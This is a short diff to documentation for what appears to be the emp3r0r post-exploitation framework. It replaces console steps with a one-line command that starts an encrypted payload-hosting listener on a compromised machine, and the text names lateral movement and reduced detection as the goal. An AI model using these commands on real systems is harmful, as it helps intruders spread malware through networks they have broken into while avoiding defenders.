@@ -62,15 +62,7 @@ go build -o listener
 From the emp3r0r console, run the listener on a compromised agent:
 
 ```bash
-use listener
-set listener http_aes_compressed  # or tcp_aes_compressed, udp_aes_compressed
-set port 8080
-set payload /tmp/agent
-set compression on
-set passphrase my_secret_key
-run
+listener --listener http_aes_compressed --port 8080 --payload /tmp/agent --compression on --passphrase my_secret_key
 ```
 
 This enables lateral movement by hosting payloads directly from compromised machines, reducing detection and improving delivery speed.
-
-
